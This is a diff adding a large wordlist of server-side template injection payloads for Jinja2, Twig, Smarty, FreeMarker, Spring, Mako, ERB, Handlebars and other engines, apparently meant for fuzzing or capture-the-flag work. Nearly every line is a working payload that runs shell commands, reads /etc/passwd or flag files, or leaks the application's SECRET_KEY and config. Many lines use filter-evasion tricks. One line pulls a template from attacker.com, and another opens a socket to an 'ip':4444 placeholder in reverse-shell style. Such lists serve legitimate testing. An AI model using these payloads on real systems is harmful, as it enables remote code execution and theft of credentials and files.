@@ -1,0 +1,293 @@
+{{7*7}}
+{{7*'7'}}
+{{4*4}}[[5*5]]
+${7*7}
+${{7*7}}
+<%= 7 * 7 %>
+<%=7*7%>
+@(1+2)
+{7*7}
+[[7*7]]
+{=7*7}
+*{7*7}
+${donotexists|42*42}
+[[${42*42}]]
+${{<%[%'"}}%\
+a{{bar}}b
+{{dump(app)}}
+{{request}}
+{{self}}
+{{config}}
+{{g}}
+{{_self}}
+{{_context}}
+{{SSTI}}
+{{ssti}}
+{{7*7}}<!-- -->
+{{/*7*7*/}}
+{# #}
+{# comment #}
+{{ 7*7 }}
+{{ 7*'7' }}
+{=7*7=}
+\n=7*7\n
+{{config.items()}}
+{{config.keys()}}
+{{config.values()}}
+{{config.__class__}}
+{{config.__class__.__name__}}
+{{self.__dict__}}
+{{request.environ}}
+{{request.application}}
+{$smarty.version}
+{$smarty.config}
+{$smarty.template}
+{{_self.getTemplateName().__toString}}
+{{_context|length}}
+{{_context|keys|first}}
+{{constant('Twig_Environment::VERSION')}}
+{{constant('Twig_Environment::VERSION_ID')}}
+{{app.request.server.all|join(',')}}
+{{'a'.toUpperCase()}}
+<%= File.open('/etc/passwd').read %>
+<%= ERB.version() %>
+1/0
+{{''.__class__}}
+{{[].__class__}}
+{{{}.__class__}}
+{{''.join}}
+{{''.__class__.__mro__}}
+{{[].__class__.__mro__}}
+{{{}.__class__.__mro__}}
+{{''.__class__.__mro__[1]}}
+{{''.__class__.__mro__[2]}}
+{{[].__class__.__base__}}
+{{{}.__class__.__base__}}
+{{''.__class__.__base__}}
+{{''.__class__.__mro__[1].__subclasses__()}}
+{{[].__class__.__base__.__subclasses__()}}
+{{{}.__class__.__base__.__subclasses__()}}
+{{''.__class__.__mro__[2].__subclasses__()}}
+{{request.__class__.__mro__[1].__subclasses__()}}
+{{request.__class__.__mro__[8].__subclasses__()}}
+{{request.__class__.__mro__[9].__subclasses__()}}
+{{config.__class__.__init__.__globals__['os'].popen('id').read()}}
+{{lipsum.__globals__['os'].popen('id').read()}}
+{{lipsum.__globals__['os'].popen('ls').read()}}
+{{lipsum.__globals__['os'].popen('ls /').read()}}
+{{lipsum.__globals__['os'].popen('whoami').read()}}
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+{{joiner.__init__.__globals__.os.popen('id').read()}}
+{{namespace.__init__.__globals__.os.popen('id').read()}}
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{get_flashed_messages.__globals__['__builtins__']['__import__']('os').popen('id').read()}}
+{{url_for.__globals__['__builtins__']['__import__']('os').popen('id').read()}}
+{{g.pop.__globals__['__builtins__']['__import__']('os').popen('id').read()}}
+{%for c in [].__class__.__base__.__subclasses__()%}{{c.__name__}},{%endfor%}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen('id').read()}}{%endif%}{%endfor%}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if 'os' in x.__init__.__globals__ %}{{x.__init__.__globals__['os'].popen('id').read()}}{% endif %}{% endfor %}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if 'popen' in x.__init__.__globals__ %}{{x.__init__.__globals__['popen']('id').read()}}{% endif %}{% endfor %}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "Popen" in x.__name__ %}{{x('id',shell=True,stdout=-1).communicate()}}{%endif%}{% endfor %}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if x.__init__ is defined and x.__init__.__globals__ is defined and 'eval' in x.__init__.__globals__['__builtins__'] %}{{x.__init__.__globals__['__builtins__']['eval']('__import__("os").popen("id").read()')}}{% endif %}{% endfor %}
+{{''.__class__.__mro__[1].__subclasses__()[40]('/etc/passwd').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__.__builtins__['open']('/etc/passwd').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[104].__init__.__globals__['sys'].modules['os'].popen('id').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[230]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{''.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{''.__class__.__mro__[2].__subclasses__()[40]('/etc/passwd').read()}}
+{{config.items()[4][1].__class__.__mro__[2].__subclasses__()[40]("/etc/passwd").read()}}
+{{''.__class__.mro()[1].__subclasses__()[396]('cat flag.txt',shell=True,stdout=-1).communicate()[0].strip()}}
+{{[].__class__.__base__.__subclasses__()[40]('/etc/passwd').read()}}
+{{[].__class__.__base__.__subclasses__()[59].__init__.__globals__.__builtins__['open']('/etc/passwd').read()}}
+{{[].__class__.__base__.__subclasses__()[104].__init__.__globals__['sys'].modules['os'].popen('id').read()}}
+{{[].__class__.__base__.__subclasses__()[230]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{[].__class__.__base__.__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{().__class__.__bases__[0].__subclasses__()[59].__init__.__globals__.__builtins__['open']('/etc/passwd').read()}}
+{{().__class__.__bases__[0].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{"".__class__.__bases__[0].__subclasses__()[40]("/etc/passwd").read()}}
+{{dict.__bases__[0].__subclasses__()[40]('/etc/passwd').read()}}
+{{dict.__bases__[0].__subclasses__()[59].__init__.__globals__.__builtins__['open']('/etc/passwd').read()}}
+{{dict.__bases__[0].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{request.__class__._load_form_data.__globals__.__builtins__.open('/etc/passwd').read()}}
+{{request.__class__._load_form_data.__globals__.__builtins__.__import__('os').popen('id').read()}}
+{{get_flashed_messages.__globals__.__builtins__.open('/etc/passwd').read()}}
+{{url_for.__globals__['__builtins__']['eval']("__import__('os').popen('id').read()")}}
+{{url_for.__globals__['__builtins__']['exec']("__import__('os').popen('id').read()")}}
+{{url_for.__globals__['current_app'].config['SECRET_KEY']}}
+{{self._TemplateReference__context.cycler.__init__.__globals__.os}}
+{{self._TemplateReference__context.joiner.__init__.__globals__.os}}
+{{self._TemplateReference__context.namespace.__init__.__globals__.os}}
+{{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}
+{{self._TemplateReference__context.joiner.__init__.__globals__.os.popen('id').read()}}
+{{self._TemplateReference__context.namespace.__init__.__globals__.os.popen('id').read()}}
+{{self.__dict__._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}
+{{self.__dict__._TemplateReference__context.lipsum.__globals__.os.popen('id').read()}}
+{{self.__dict__._TemplateReference__context.joiner.__init__.__globals__.os.popen('id').read()}}
+{{self.__dict__._TemplateReference__context.namespace.__init__.__globals__.os.popen('id').read()}}
+{{request.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{config.__class__.__mro__[1].__subclasses__()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{''.__class__.__mro__[1].__subclasses__()[396].__init__.__globals__['sys'].modules['os'].popen('id').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[230].__init__.__globals__['sys'].modules['os'].popen('id').read()}}
+{{''.__class__.__mro__[1].__subclasses__()[59].__init__.__globals__['sys'].modules['os'].popen('id').read()}}
+{%import os%}{{os.popen('id').read()}}
+{%import subprocess%}{{subprocess.check_output('id',shell=True)}}
+{%import pty%}{{pty.spawn('/bin/bash')}}
+{{lipsum|attr('\x5f\x5fglobals\x5f\x5f')}}
+{{lipsum|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{cycler|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{joiner|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{namespace|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fbuiltins\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{config|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('os')|attr('popen')('id')|attr('read')()}}
+{{lipsum|attr("__globals__")|attr("__getitem__")("os")|attr("popen")("id")|attr("read")()}}
+{{cycler|attr("__init__")|attr("__globals__")|attr("__getitem__")("os")|attr("popen")("id")|attr("read")()}}
+{{joiner|attr("__init__")|attr("__globals__")|attr("__getitem__")("os")|attr("popen")("id")|attr("read")()}}
+{{namespace|attr("__init__")|attr("__globals__")|attr("__getitem__")("os")|attr("popen")("id")|attr("read")()}}
+{{request|attr("application")|attr("__globals__")|attr("__getitem__")("__builtins__")|attr("__getitem__")("__import__")("os")|attr("popen")("id")|attr("read")()}}
+{{config|attr('__class__')|attr('__init__')|attr('__globals__')|attr('__getitem__')('os')|attr('popen')('id')|attr('read')()}}
+{{self|attr('_TemplateReference__context')|attr('cycler')|attr('__init__')|attr('__globals__')|attr('os')|attr('popen')('id')|attr('read')()}}
+{{request|attr([request.args.usc*2,request.args.class,request.args.usc*2]|join)}}
+{{request|attr(["_"*2,"class","_"*2]|join)}}
+{{request|attr(["__","class","__"]|join)}}
+{{request|attr("__class__")}}
+{{request.__class__}}
+{{lipsum['\x5f\x5fglobals\x5f\x5f']['os'].popen('id').read()}}
+{{cycler['\x5f\x5finit\x5f\x5f']['\x5f\x5fglobals\x5f\x5f']['os'].popen('id').read()}}
+{{request['application']['\x5f\x5fglobals\x5f\x5f']['\x5f\x5fbuiltins\x5f\x5f']['\x5f\x5fimport\x5f\x5f']('os').popen('id').read()}}
+{{''['\x5f\x5fclass\x5f\x5f']['\x5f\x5fmro\x5f\x5f'][1]['\x5f\x5fsubclasses\x5f\x5f']()[396]('id',shell=True,stdout=-1).communicate()[0].strip()}}
+{{cycler.__init__.__globals__['os'].popen('id').read()}}
+{{joiner.__init__.__globals__['os'].popen('id').read()}}
+{{namespace.__init__.__globals__['os'].popen('id').read()}}
+{%set chr=lipsum.__globals__.__builtins__.chr%}{{lipsum.__globals__[chr(111)%2bchr(115)].popen('id').read()}}
+{%set chr=lipsum.__globals__.__builtins__.chr%}{%set cmd=chr(105)%2bchr(100)%}{{lipsum.__globals__.os.popen(cmd).read()}}
+{{x.__init__.__globals__['__builtins__']['eval']('__import__("os").popen("id").read()')}}
+{{lipsum.__globals__['__builtins__']['eval']('__import__("os").popen("id").read()')}}
+{{lipsum.__globals__['__builtins__']['exec']('import os;os.popen("id").read()')}}
+{{lipsum.__globals__.__builtins__.eval('__import__("os").popen("id").read()')}}
+{{lipsum.__globals__.__builtins__.exec('import os;print(os.popen("id").read())')}}
+{{cycler.__init__.__globals__.__builtins__.eval('__import__("os").popen("id").read()')}}
+{{joiner.__init__.__globals__.__builtins__.eval('__import__("os").popen("id").read()')}}
+{{namespace.__init__.__globals__.__builtins__.eval('__import__("os").popen("id").read()')}}
+{%with a=request|attr("application")%}{%with b=a|attr("__globals__")%}{%with c=b|attr("__getitem__")%}{%with d=c("__builtins__")%}{%with e=d|attr("__getitem__")%}{%with f=e("__import__")%}{%with g=f("os")%}{%with h=g|attr("popen")%}{%with i=h("id")%}{%with j=i|attr("read")%}{{j()}}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}{%endwith%}
+{%set x=lipsum|attr("\x5f\x5fglobals\x5f\x5f")%}{%set y=x|attr("\x5f\x5fgetitem\x5f\x5f")%}{%set z=y("os")%}{%set a=z|attr("popen")%}{%set b=a("id")%}{%set c=b|attr("read")%}{{c()}}
+{{request.application.__self__._get_data_for_json.__globals__['json'].JSONEncoder.default.__globals__['current_app'].config.items()}}
+{{request.application.__self__._get_data_for_json.__globals__['json'].JSONEncoder.default.__globals__['current_app'].config.FLAG}}
+{{request.application.__self__._get_data_for_json.__globals__['json'].JSONEncoder.default.__globals__['current_app'].jinja_env.globals.items()}}
+{{request.application.__self__._get_data_for_json.__globals__['json'].JSONEncoder.default.__globals__['current_app'].jinja_env.globals['os'].popen('id').read()}}
+{{()|attr('__class__')|attr('__bases__')|attr('__getitem__')(0)|attr('__subclasses__')()|attr('__getitem__')(132)|attr('__init__')|attr('__globals__')|attr('__getitem__')('popen')('id')|attr('read')()}}
+{{()|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fbase\x5f\x5f')|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('__getitem__')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen')('id')|attr('read')()}}
+{{()|attr('__'.'class__')|attr('__'.'base__')|attr('__'.'subclasses__'+'()')()|attr('__getitem__')(132)|attr('__'.'init__')|attr('__'.'globals__')|attr('__getitem__')('popen')('id')|attr('read')()}}
+{# #}{{config.items()}}
+{# #}{% for x in config.__class__.__init__.__globals__['os'].popen('id').read() %}{{x}}{% endfor %}
+{# #}{% for x in ().__class__.__base__.__subclasses__() %}{% if 'os' in x.__init__.__globals__ %}{{x.__init__.__globals__['os'].popen('id').read()}}{% endif %}{% endfor %}
+{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id")}}
+{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("id")}}
+{{['id']|filter('system')}}
+{{['cat\x20/etc/passwd']|filter('system')}}
+{{['cat$IFS/etc/passwd']|filter('system')}}
+{{['ls /']|filter('system')}}
+{{['cat /flag']|filter('system')}}
+{{_context|keys|join(',')}}
+{{include("http://attacker.com/payload.twig")}}
+{system('id')}
+{system('ls /')}
+{system('cat /flag')}
+{if system('id')}{/if}
+{php}echo `id`;{/php}
+{php}system('ls');{/php}
+{literal}<script>alert(1)</script>{/literal}
+<#assign ex = "freemarker.template.utility.Execute"?new()>${ ex("id")}
+[#assign ex = 'freemarker.template.utility.Execute'?new()]${ ex('id')}
+${"freemarker.template.utility.Execute"?new()("id")}
+${T(java.lang.Runtime).getRuntime().exec('id')}
+${T(java.lang.System).getenv()}
+${T(java.lang.Runtime).getRuntime().exec('cat etc/passwd')}
+${T(org.apache.commons.io.IOUtils).toString(T(java.lang.Runtime).getRuntime().exec("id").getInputStream())}
+.version
+.current_template_name
+.locale_object
+$context.keys
+$context.TOOLS_VERSION
+$field.in("org.apache.velocity.runtime.VelocityEngineVersion")
+$proc.waitFor()
+${product.getClass().getProtectionDomain().getClassLoader().loadClass("java.lang.Runtime").getMethod("getRuntime", null).invoke(null, null).exec("id")}
+[[${T(java.lang.Runtime).getRuntime().exec('id')}]]
+[[${T(java.lang.Runtime).getRuntime().exec(new String[]{'bash','-c','id'})}]]
+${self.module.cache.util.os.system("id")}
+${self.module.runtime.util.os.system("id")}
+${self.template.module.cache.util.os.system("id")}
+${self.module.cache.compat.inspect.os.system("id")}
+${self.__init__.__globals__['util'].os.system('id')}
+${self.template.module.runtime.util.os.system("id")}
+${self.module.filters.compat.inspect.os.system("id")}
+${self.module.runtime.compat.inspect.os.system("id")}
+${self.module.runtime.exceptions.util.os.system("id")}
+${self.template.__init__.__globals__['os'].system('id')}
+${self.module.cache.util.compat.inspect.os.system("id")}
+${self.module.runtime.util.compat.inspect.os.system("id")}
+${self.template._mmarker.module.cache.util.os.system("id")}
+${self.template.module.cache.compat.inspect.os.system("id")}
+${self.module.cache.compat.inspect.linecache.os.system("id")}
+${self.template._mmarker.module.runtime.util.os.system("id")}
+${self.attr._NSAttr__parent.module.cache.util.os.system("id")}
+${self.template.module.filters.compat.inspect.os.system("id")}
+${self.template.module.runtime.compat.inspect.os.system("id")}
+${self.module.filters.compat.inspect.linecache.os.system("id")}
+${self.module.runtime.compat.inspect.linecache.os.system("id")}
+${self.template.module.runtime.exceptions.util.os.system("id")}
+${self.attr._NSAttr__parent.module.runtime.util.os.system("id")}
+${self.context._with_template.module.cache.util.os.system("id")}
+${self.module.runtime.exceptions.compat.inspect.os.system("id")}
+${self.template.module.cache.util.compat.inspect.os.system("id")}
+${self.context._with_template.module.runtime.util.os.system("id")}
+${self.module.cache.util.compat.inspect.linecache.os.system("id")}
+${self.template.module.runtime.util.compat.inspect.os.system("id")}
+${self.module.runtime.util.compat.inspect.linecache.os.system("id")}
+${self.module.runtime.exceptions.traceback.linecache.os.system("id")}
+${self.module.runtime.exceptions.util.compat.inspect.os.system("id")}
+${self.template._mmarker.module.cache.compat.inspect.os.system("id")}
+${self.template.module.cache.compat.inspect.linecache.os.system("id")}
+${self.attr._NSAttr__parent.template.module.cache.util.os.system("id")}
+${self.template._mmarker.module.filters.compat.inspect.os.system("id")}
+${self.template._mmarker.module.runtime.compat.inspect.os.system("id")}
+${self.attr._NSAttr__parent.module.cache.compat.inspect.os.system("id")}
+${self.template._mmarker.module.runtime.exceptions.util.os.system("id")}
+${self.template.module.filters.compat.inspect.linecache.os.system("id")}
+${self.template.module.runtime.compat.inspect.linecache.os.system("id")}
+${self.attr._NSAttr__parent.template.module.runtime.util.os.system("id")}
+${self.context._with_template._mmarker.module.cache.util.os.system("id")}
+${self.template.module.runtime.exceptions.compat.inspect.os.system("id")}
+${self.attr._NSAttr__parent.module.filters.compat.inspect.os.system("id")}
+${self.attr._NSAttr__parent.module.runtime.compat.inspect.os.system("id")}
+${self.context._with_template.module.cache.compat.inspect.os.system("id")}
+${self.module.runtime.exceptions.compat.inspect.linecache.os.system("id")}
+${self.attr._NSAttr__parent.module.runtime.exceptions.util.os.system("id")}
+${self.context._with_template._mmarker.module.runtime.util.os.system("id")}
+${self.context._with_template.module.filters.compat.inspect.os.system("id")}
+${self.context._with_template.module.runtime.compat.inspect.os.system("id")}
+${self.context._with_template.module.runtime.exceptions.util.os.system("id")}
+${self.template.module.runtime.exceptions.traceback.linecache.os.system("id")}
+<%= system('id') %>
+<%= `id` %>
+<%= `cat /etc/passwd` %>
+<%=`whoami`%>
+<%= File.read('/flag') %>
+{{this}}
+{{@root}}
+{{constructor.constructor('return process.mainModule.require(\"child_process\").execSync(\"id\")')()}}
+{{'a'.getClass().forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript').eval("new java.lang.String('xxx')")}}
+{{'a'.getClass().forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript').eval("var x=new java.lang.ProcessBuilder; x.command(\"whoami\"); x.start()")}}
+{{'a'.getClass().forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript').eval("var x=new java.lang.ProcessBuilder; x.command(\"netstat\"); org.apache.commons.io.IOUtils.toString(x.start().getInputStream())")}}
+{{'a'.getClass().forName('javax.script.ScriptEngineManager').newInstance().getEngineByName('JavaScript').eval("var x=new java.lang.ProcessBuilder; x.command(\"uname\",\"-a\"); org.apache.commons.io.IOUtils.toString(x.start().getInputStream())")}}
+{% for x in ().__class__.__base__.__subclasses__() %}{% if "warning" in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen("python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"ip\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/cat\", \"flag.txt\"]);'").read().zfill(417)}}{%endif%}{% endfor %}
+(1/0).zxy.zxy
+{{1/0}}
+${1/0}
+<%= 1/0 %>
+{{"".__class__.__mro__[1].__subclasses__()[40]}}
+{{config.__class__.__init__.__globals__}}
+{{lipsum.__globals__.keys()}}
+{{cycler.__init__.__globals__.keys()}}
+{{''.__class__.__base__.__subclasses__()|length}}
+{{get_flashed_messages.__globals__}}
+{{url_for.__globals__}}
